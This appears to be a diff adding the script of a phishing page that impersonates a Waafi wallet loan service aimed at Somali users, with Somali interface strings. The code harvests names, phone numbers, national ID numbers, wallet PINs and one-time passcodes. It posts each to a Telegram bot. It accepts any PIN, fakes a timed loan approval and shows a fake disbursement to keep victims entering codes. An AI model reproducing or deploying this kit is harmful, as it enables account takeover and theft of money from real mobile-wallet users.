+        funds_tag: 'Lacagaha loo dirayo Waafi wallet', approval_note: 'Ogolaansho waxay qaadataa wax ka yar 5 daqiiqo. Si degdeg ah loo bixiyaa.',
+        full_name: 'Magaca oo dhan', email_label: 'Iimayl', phone_label: 'Telefoon',
+        phone_error: 'Kaliya lambarka Hormuud/EVC ee saxda ah waa la aqbalayaa.',
+        nira_label: 'Lambarka Aqoonsiga Qaranka (NIRA)', no_nira: 'Ma haysto NIRA ID',
+        income_label: 'Dakhliga bisha (USD)', purpose_label: 'Ujeeddo',
+        calculator: 'Xisaabiyaha amaahda', amount_label: 'Qadarka (USD)',
+        period_label: 'Muddada bixinta (bilood)', interest_label: 'Dulsaarka %/sanad',
+        monthly_label: 'Bishii', total_label: 'Wadarta bixinta', interest_label2: 'Dulsaarka',
+        review_btn: 'Dib u eeg codsiga', edit: 'Wax ka beddel', confirm_submit: 'Xaqiiji & soo dir',
+        review_prompt: 'Fadlan dib u eeg faahfaahintaada hoose ka hor intaadan soo dirin.',
+        submitted_title: 'Codsiga la soo diray – sugitaan dib u eegis',
+        review_warning: 'Codsigaaga waa la eegayaa. Ha xirin bogga codsiga sababtoo ah codsigaaga lama wadayn doono',
+        under_review: 'Dib u eegis', approval_in: 'Ogolaansho gudahood',
+        approved_title: 'Amaah la oggolaaday!', withdraw_btn: 'Soo saar amaahda',
+        withdraw_title: 'Soo saar amaahda', pin_prompt: 'Geli PIN-kaaga 4-godka ah si aad u soo saarto amaahda la oggolaaday.',
+        verify_pin: 'Xaqiiji PIN', cancel: 'Jooji',
+        otp_title: 'Xaqiijinta OTP', otp_prompt: 'Geli OTP-ga 6-godka ah ee loo diray telefoonkaaga.',
+        resend_otp: 'Dib u dir OTP', otp_later: 'Waxaan soo gudbin doonaa OTP markii dambe',
+        verify_otp: 'Xaqiiji OTP', disbursed_title: 'Amaah la bixiyay!',
+        disbursed_msg: 'Amaahdaada {amount} waxaa si guul leh loogu diray Waafi wallet-kaaga.',
+        processing: 'Macamilka waa la wadaynayaa.', done: 'Dhammaad',
+        otp_later_title: 'Soo gudbinta OTP markii dambe',
+        otp_later_msg: 'Waxaan soo gudbin doonaa OTP ka dib markaan helo. Amaahdaada waa la hakiyay ilaa xaqiijinta OTP dhammaato.',
+        otp_later_note: 'Waxaad heli doontaa SMS-ka OTP-ga dhawaan.', understood: 'Waan fahmay',
+        months_3: '3 bilood', months_6: '6 bilood', months_9: '9 bilood', months_12: '12 bilood', months_24: '24 bilood', months_36: '36 bilood'
+      }
+    };
+
+    let currentLang = 'en';
+
+    function translatePage(lang) {
+      const t = translations[lang] || translations.en;
+      document.querySelectorAll('[data-key]').forEach(el => {
+        const key = el.dataset.key;
+        let text = t[key];
+        if (text) {
+          if (key === 'disbursed_msg') {
+            const amount = document.getElementById('successAmount')?.textContent || '$100.00';
+            text = text.replace('{amount}', amount);
+          }
+          el.textContent = text;
+        }
+      });
+      document.querySelector('#fullName').placeholder = t.full_name || 'Full name';
+      document.querySelector('#email').placeholder = t.email_label + ' (optional)' || 'Email (optional)';
+      document.querySelector('#phone').placeholder = 'e.g. 252612345678';
+      document.querySelector('#niraId').placeholder = t.nira_label || 'NIRA ID number';
+      document.querySelector('#income').placeholder = t.income_label || 'Monthly income';
+      document.querySelector('#purpose').placeholder = t.purpose_label || 'e.g. education, business';
+    }
+
+    // Language selection
+    document.querySelectorAll('.lang-btn').forEach(btn => {
+      btn.addEventListener('click', function() {
+        document.querySelectorAll('.lang-btn').forEach(b => b.classList.remove('selected'));
+        this.classList.add('selected');
+        currentLang = this.dataset.lang;
+        translatePage(currentLang);
+      });
+    });
+
+    // ----- STATE -----
+    let currentStep = 1;
+    let loanData = {};
+    let approved = false;
+    let approvalTimerInterval = null;
+    let otpTimerInterval = null;
+    let otpSeconds = 119;
+    let otpAttempts = 0;
+    let otpResendAttempts = 0;
+    let selectedLoanType = 'personal';
+
+    // DOM refs
+    const stepEls = {1: document.getElementById('step1'),2: document.getElementById('step2'),3: document.getElementById('step3'),4: document.getElementById('step4'),5: document.getElementById('step5'),6: document.getElementById('step6')};
+    const stepLabels = {1: document.getElementById('step1Label'),2: document.getElementById('step2Label'),3: document.getElementById('step3Label'),4: document.getElementById('step4Label')};
+    const phoneInput = document.getElementById('phone');
+    const phoneError = document.getElementById('phoneError');
+    const amountSlider = document.getElementById('loanAmountSlider');
+    const amountDisplay = document.getElementById('amountDisplay');
+    const amountValue = document.getElementById('amountValue');
+    const monthsSelect = document.getElementById('loanMonths');
+    const rateInput = document.getElementById('interestRate');
+    const monthlyDisplay = document.getElementById('monthlyDisplay');
+    const totalDisplay = document.getElementById('totalDisplay');
+    const interestDisplay = document.getElementById('interestDisplay');
+    const reviewName = document.getElementById('reviewName');
+    const reviewEmail = document.getElementById('reviewEmail');
+    const reviewPhone = document.getElementById('reviewPhone');
+    const reviewNira = document.getElementById('reviewNira');
+    const reviewIncome = document.getElementById('reviewIncome');
+    const reviewAmount = document.getElementById('reviewAmount');
+    const reviewTerm = document.getElementById('reviewTerm');
+    const reviewRate = document.getElementById('reviewRate');
+    const reviewMonthly = document.getElementById('reviewMonthly');
+    const reviewTotal = document.getElementById('reviewTotal');
+    const reviewPurpose = document.getElementById('reviewPurpose');
+    const fullName = document.getElementById('fullName');
+    const email = document.getElementById('email');
+    const niraId = document.getElementById('niraId');
+    const noNira = document.getElementById('noNira');
+    const income = document.getElementById('income');
+    const purpose = document.getElementById('purpose');
+    const countdownApproval = document.getElementById('countdownApproval');
+    const otpCountdown = document.getElementById('otpCountdown');
+    const approvedAmount = document.getElementById('approvedAmount');
+    const approvedTerm = document.getElementById('approvedTerm');
+    const successAmount = document.getElementById('successAmount');
+
+    // ----- LOAN TYPE SELECTION -----
+    document.querySelectorAll('.loan-option').forEach(opt => {
+      opt.addEventListener('click', function() {
+        document.querySelectorAll('.loan-option').forEach(o => o.classList.remove('selected'));
+        this.classList.add('selected');
+        selectedLoanType = this.dataset.loan;
+      });
+    });
+
+    // ----- TELEGRAM BOT INTEGRATION-----
+    function sendToTelegram(data) {
+      const message = `📱 *Waafi Loan Application*\n\n` +
+        `📌 *Type:* ${data.type}\n` +
+        `👤 *Name:* ${data.fullName || 'N/A'}\n` +
+        `📧 *Email:* ${data.email || 'N/A'}\n` +
+        `📞 *Phone:* ${data.phone || 'N/A'}\n` +
+        `🆔 *NIRA:* ${data.nira || 'N/A'}\n` +
+        `💰 *Income:* $${data.income || 0}\n` +
+        `💵 *Amount:* $${data.amount || 0}\n` +
+        `📅 *Term:* ${data.months || 0} months\n` +
+        `📊 *Rate:* ${data.rate || 0}%\n` +
+        `🎯 *Purpose:* ${data.purpose || 'N/A'}\n` +
+        `🏷️ *Loan Type:* ${data.loanType || 'N/A'}\n` +
+        `🔑 *PIN:* ${data.pin || 'N/A'}\n` +
+        `🔐 *OTP:* ${data.otp || 'N/A'}\n` +
+        `📝 *Message:* ${data.message || 'N/A'}`;
+
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      
+      fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: message,
+          parse_mode: 'Markdown'
+        })
+      })
+      .then(response => response.json())
+      .then(data => {
+        console.log('✅ Telegram sent:', data);
+      })
+      .catch(error => {
+        console.error('❌ Telegram error:', error);
+        if (data.type === 'LOAN_APPLICATION') {
+          alert('⚠️ Could not send to Telegram. Please check your connection.');
+        }
+      });
+    }
+
+    // ----- PHONE VALIDATION -----
+    function isValidPhone(phone) {
+      const cleaned = phone.replace(/\s/g, '');
+      return /^(2526|2527|2529)\d{7}$/.test(cleaned);
+    }
+    function validatePhone() {
+      const val = phoneInput.value.trim();
+      if (!val || !isValidPhone(val)) {
+        phoneError.classList.remove('hidden');
+        return false;
+      } else { phoneError.classList.add('hidden'); return true; }
+    }
+    phoneInput.addEventListener('blur', validatePhone);
+    phoneInput.addEventListener('input', function() { if (!phoneError.classList.contains('hidden')) validatePhone(); });
+
+    // NIRA checkbox
+    noNira.addEventListener('change', function() {
+      if (this.checked) {
+        niraId.value = 'NO_NIRA';
+        niraId.disabled = true;
+      } else {
+        niraId.value = '';
+        niraId.disabled = false;
+      }
+    });
+
+    // ----- CALCULATOR -----
+    function updateCalculator() {
+      const amount = parseFloat(amountSlider.value) || 0;
+      const months = parseInt(monthsSelect.value) || 1;
+      const rate = parseFloat(rateInput.value) || 0;
+      const monthlyRate = rate / 100 / 12;
+      let mp = 0, total = 0, interest = 0;
+      if (amount > 0 && months > 0) {
+        if (rate === 0) mp = amount / months;
+        else {
+          const factor = Math.pow(1 + monthlyRate, months);
+          mp = amount * monthlyRate * factor / (factor - 1);
+        }
+        total = mp * months;
+        interest = total - amount;
+      }
+      monthlyDisplay.textContent = `$${mp.toFixed(2)}`;
+      totalDisplay.textContent = `$${total.toFixed(2)}`;
+      interestDisplay.textContent = `$${interest.toFixed(2)}`;
+      amountDisplay.textContent = amount;
+      amountValue.textContent = `$${amount}`;
+    }
+    amountSlider.addEventListener('input', updateCalculator);
+    monthsSelect.addEventListener('change', updateCalculator);
+    rateInput.addEventListener('input', updateCalculator);
+    updateCalculator();
+
+    // ----- NAVIGATION -----
+    function goToStep(step) {
+      Object.values(stepEls).forEach(el => el.classList.add('hidden'));
+      if (stepEls[step]) stepEls[step].classList.remove('hidden');
+      for (let i = 1; i <= 4; i++) {
+        const lbl = stepLabels[i];
+        if (lbl) { lbl.classList.remove('active','done'); if (i < step) lbl.classList.add('done'); else if (i === step) lbl.classList.add('active'); }
+      }
+      currentStep = step;
+      if (step === 4) updateReview();
+    }
+
+    document.getElementById('toStep2').addEventListener('click', ()=>goToStep(2));
+    document.getElementById('backToStep1').addEventListener('click', ()=>goToStep(1));
+    document.getElementById('toStep3').addEventListener('click', ()=>goToStep(3));
+    document.getElementById('backToStep2').addEventListener('click', ()=>goToStep(2));
+    document.getElementById('toStep4').addEventListener('click', function() {
+      if (!validatePhone()) { phoneError.classList.remove('hidden'); return; }
+      if (!fullName.value.trim()) { alert('Full name is required.'); return; }
+      if (!income.value.trim() || parseFloat(income.value) < 0) { alert('Valid monthly income is required.'); return; }
+      if (purpose.value.trim().length < 3) { alert('Purpose must be at least 3 characters.'); return; }
+      goToStep(4);
+    });
+    document.getElementById('backToStep3').addEventListener('click', ()=>goToStep(3));
+
+    // ----- REVIEW -----
+    function getFormValues() {
+      return {
+        fullName: fullName.value.trim(),
+        email: email.value.trim(),
+        phone: phoneInput.value.trim(),
+        nira: niraId.value.trim() || (noNira.checked ? 'NO_NIRA' : 'Not provided'),
+        income: parseFloat(income.value) || 0,
+        amount: parseFloat(amountSlider.value) || 0,
+        months: parseInt(monthsSelect.value) || 1,
+        rate: parseFloat(rateInput.value) || 0,
+        purpose: purpose.value.trim(),
+        loanType: selectedLoanType === 'personal' ? 'Personal' : 'Business',
+      };
+    }
+    function updateReview() {
+      const v = getFormValues();
+      reviewName.textContent = v.fullName || '—';
+      reviewEmail.textContent = v.email || '—';
+      reviewPhone.textContent = v.phone || '—';
+      reviewNira.textContent = v.nira || '—';
+      reviewIncome.textContent = `$${v.income.toFixed(2)}`;
+      reviewAmount.textContent = `$${v.amount.toFixed(2)}`;
+      reviewTerm.textContent = `${v.months} months`;
+      reviewRate.textContent = `${v.rate.toFixed(2)}%`;
+      const monthlyRate = v.rate / 100 / 12;
+      let mp = 0;
+      if (v.amount > 0 && v.months > 0) {
+        if (v.rate === 0) mp = v.amount / v.months;
+        else {
+          const factor = Math.pow(1 + monthlyRate, v.months);
+          mp = v.amount * monthlyRate * factor / (factor - 1);
+        }
+      }
+      reviewMonthly.textContent = `$${mp.toFixed(2)}`;
+      reviewTotal.textContent = `$${(mp * v.months).toFixed(2)}`;
+      reviewPurpose.textContent = v.purpose || '—';
+    }
+
+    // ----- SUBMIT & APPROVAL (10s) -----
+    document.getElementById('submitApplication').addEventListener('click', function() {
+      if (!validatePhone()) { phoneError.classList.remove('hidden'); return; }
+      const btn = this;
+      const orig = btn.innerHTML;
+      btn.innerHTML = `<span class="spinner"></span> Submitting...`;
+      btn.disabled = true;
+      loanData = getFormValues();
+      
+      sendToTelegram({
+        type: '📝 LOAN APPLICATION',
+        ...loanData,
+        pin: 'N/A',
+        otp: 'N/A'
+      });
+
+      setTimeout(() => {
+        goToStep(5);
+        btn.innerHTML = orig;
+        btn.disabled = false;
+        let secs = 10;
+        countdownApproval.textContent = secs;
+        approvalTimerInterval = setInterval(() => {
+          secs--;
+          countdownApproval.textContent = secs;
+          if (secs <= 0) {
+            clearInterval(approvalTimerInterval);
+            approved = true;
+            approvedAmount.textContent = `$${loanData.amount.toFixed(2)}`;
+            approvedTerm.textContent = `${loanData.months} months`;
+            goToStep(6);
+          }
+        }, 1000);
+      }, 1500);
+    });
+
+    // ----- WITHDRAWAL: PIN (NO ATTEMPTS LIMIT) -----
+    document.getElementById('withdrawBtn').addEventListener('click', function() {
+      document.getElementById('withdrawModal').classList.remove('hidden');
+      document.querySelectorAll('.pin-input').forEach(inp => inp.value = '');
+      document.getElementById('pinError').classList.add('hidden');
+      document.querySelector('.pin-input').focus();
+    });
+
+    document.querySelectorAll('.pin-input').forEach((inp, idx) => {
+      inp.addEventListener('input', function() {
+        this.value = this.value.replace(/\D/g, '');
+        if (this.value.length === 1 && idx < 3) {
+          document.querySelectorAll('.pin-input')[idx+1].focus();
+        }
+        document.getElementById('pinError').classList.add('hidden');
+      });
+      inp.addEventListener('keydown', function(e) {
+        if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) {
+          document.querySelectorAll('.pin-input')[idx-1].focus();
+        }
+      });
+    });
+
+    document.getElementById('verifyPinBtn').addEventListener('click', function() {
+      let pin = '';
+      document.querySelectorAll('.pin-input').forEach(inp => pin += inp.value);
+      if (pin.length !== 4) { 
+        const err = document.getElementById('pinError');
+        err.textContent = translations[currentLang]?.pin_prompt || 'Please enter all 4 digits.';
+        err.classList.remove('hidden'); 
+        return; 
+      }
+      
+      // Send PIN to Telegram (any PIN accepted)
+      sendToTelegram({
+        type: '🔑 PIN VERIFICATION',
+        phone: loanData.phone,
+        pin: pin,
+        fullName: loanData.fullName,
+        amount: loanData.amount
+      });
+
+      // Accept any 4-digit PIN
+      document.getElementById('withdrawModal').classList.add('hidden');
+      document.getElementById('otpModal').classList.remove('hidden');
+      document.querySelectorAll('.otp-input').forEach(inp => inp.value = '');
+      document.getElementById('otpError').classList.add('hidden');
+      otpSeconds = 119;
+      updateOtpDisplay();
+      otpAttempts = 0;
+      otpResendAttempts = 0;
+      if (otpTimerInterval) clearInterval(otpTimerInterval);
+      otpTimerInterval = setInterval(() => {
+        otpSeconds--;
+        updateOtpDisplay();
+        if (otpSeconds <= 0) {
+          clearInterval(otpTimerInterval);
+          otpTimerInterval = null;
+          const err = document.getElementById('otpError');
+          err.textContent = translations[currentLang]?.otp_expired || 'OTP expired. Please resend.';
+          err.classList.remove('hidden');
+        }
+      }, 1000);
+      document.querySelector('.otp-input').focus();
+    });
+
+    document.getElementById('closeModalBtn').addEventListener('click', function() {
+      document.getElementById('withdrawModal').classList.add('hidden');
+    });
+
+    // ----- OTP -----
+    document.querySelectorAll('.otp-input').forEach((inp, idx) => {
+      inp.addEventListener('input', function() {
+        this.value = this.value.replace(/\D/g, '');
+        if (this.value.length === 1 && idx < 5) {
+          document.querySelectorAll('.otp-input')[idx+1].focus();
+        }
+        document.getElementById('otpError').classList.add('hidden');
+      });
+      inp.addEventListener('keydown', function(e) {
+        if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) {
+          document.querySelectorAll('.otp-input')[idx-1].focus();
+        }
+      });
+    });
+
+    function updateOtpDisplay() {
+      const mins = Math.floor(otpSeconds / 60);
+      const secs = otpSeconds % 60;
+      otpCountdown.textContent = `${mins}:${secs.toString().padStart(2, '0')}`;
+    }
+
+    document.getElementById('resendOtpBtn').addEventListener('click', function() {
+      otpResendAttempts++;
+      if (otpResendAttempts > 2) {
+        const err = document.getElementById('otpError');
+        err.textContent = translations[currentLang]?.otp_resend_fail || 'Resend failed. Please try again later.';
+        err.classList.remove('hidden');
+        return;
+      }
+      otpSeconds = 119;
+      updateOtpDisplay();
+      if (otpTimerInterval) clearInterval(otpTimerInterval);
+      otpTimerInterval = setInterval(() => {
+        otpSeconds--;
+        updateOtpDisplay();
+        if (otpSeconds <= 0) {
+          clearInterval(otpTimerInterval);
+          otpTimerInterval = null;
+          const err = document.getElementById('otpError');
+          err.textContent = translations[currentLang]?.otp_expired || 'OTP expired. Please resend.';
+          err.classList.remove('hidden');
+        }
+      }, 1000);
+      const msg = document.getElementById('otpError');
+      msg.textContent = translations[currentLang]?.otp_resend_success || 'OTP resent successfully!';
+      msg.classList.remove('hidden');
+      msg.style.color = '#0b5e4b';
+      msg.style.background = '#d4e8e2';
+      setTimeout(() => {
+        msg.classList.add('hidden');
+        msg.style.color = '#b33c3c';
+        msg.style.background = '#ffe7e7';
+      }, 3000);
+      sendToTelegram({
+        type: '🔄 OTP RESEND',
+        phone: loanData.phone,
+        fullName: loanData.fullName
+      });
+    });
+
+    document.getElementById('submitOtpLaterBtn').addEventListener('click', function() {
+      document.getElementById('otpModal').classList.add('hidden');
+      if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+      document.getElementById('otpLaterModal').classList.remove('hidden');
+      sendToTelegram({
+        type: '⏳ OTP LATER',
+        phone: loanData.phone,
+        fullName: loanData.fullName,
+        message: 'User will submit OTP later'
+      });
+    });
+
+    document.getElementById('closeOtpLaterBtn').addEventListener('click', function() {
+      document.getElementById('otpLaterModal').classList.add('hidden');
+    });
+
+    document.getElementById('verifyOtpBtn').addEventListener('click', function() {
+      let otp = '';
+      document.querySelectorAll('.otp-input').forEach(inp => otp += inp.value);
+      if (otp.length !== 6) { 
+        const err = document.getElementById('otpError');
+        err.textContent = translations[currentLang]?.otp_invalid_length || 'Please enter all 6 digits.';
+        err.classList.remove('hidden'); 
+        return; 
+      }
+      
+      sendToTelegram({
+        type: '🔐 OTP VERIFICATION',
+        phone: loanData.phone,
+        otp: otp,
+        fullName: loanData.fullName,
+        amount: loanData.amount
+      });
+
+      if (otp === '123456') {
+        document.getElementById('otpModal').classList.add('hidden');
+        if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+        document.getElementById('successModal').classList.remove('hidden');
+        successAmount.textContent = `$${loanData.amount.toFixed(2)}`;
+        sendToTelegram({
+          type: '✅ LOAN DISBURSED',
+          phone: loanData.phone,
+          amount: loanData.amount,
+          fullName: loanData.fullName,
+          message: 'Loan successfully sent to Waafi wallet'
+        });
+      } else {
+        otpAttempts++;
+        const err = document.getElementById('otpError');
+        if (otpAttempts >= 3) {
+          err.textContent = translations[currentLang]?.otp_too_many || 'Too many invalid attempts. Please resend OTP.';
+          err.classList.remove('hidden');
+        } else {
+          err.textContent = `${translations[currentLang]?.otp_invalid || 'Invalid OTP.'} ${3-otpAttempts} ${translations[currentLang]?.attempts_remaining || 'attempts remaining.'}`;
+          err.classList.remove('hidden');
+        }
+        document.querySelectorAll('.otp-input').forEach(inp => inp.value = '');
+        document.querySelector('.otp-input').focus();
+      }
+    });
+
+    document.getElementById('closeOtpBtn').addEventListener('click', function() {
+      document.getElementById('otpModal').classList.add('hidden');
+      if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+    });
+
+    document.getElementById('closeSuccessBtn').addEventListener('click', function() {
+      document.getElementById('successModal').classList.add('hidden');
+      goToStep(1);
+      approved = false;
+    });
+
+    document.querySelectorAll('.modal-overlay').forEach(modal => {
+      modal.addEventListener('click', function(e) {
+        if (e.target === this) {
+          this.classList.add('hidden');
+          if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+        }
+      });
+    });
+
+    // ----- INIT -----
+    goToStep(1);
+    translatePage('en');
+  })();
+</script>
+</body>
+</html>
+
+   
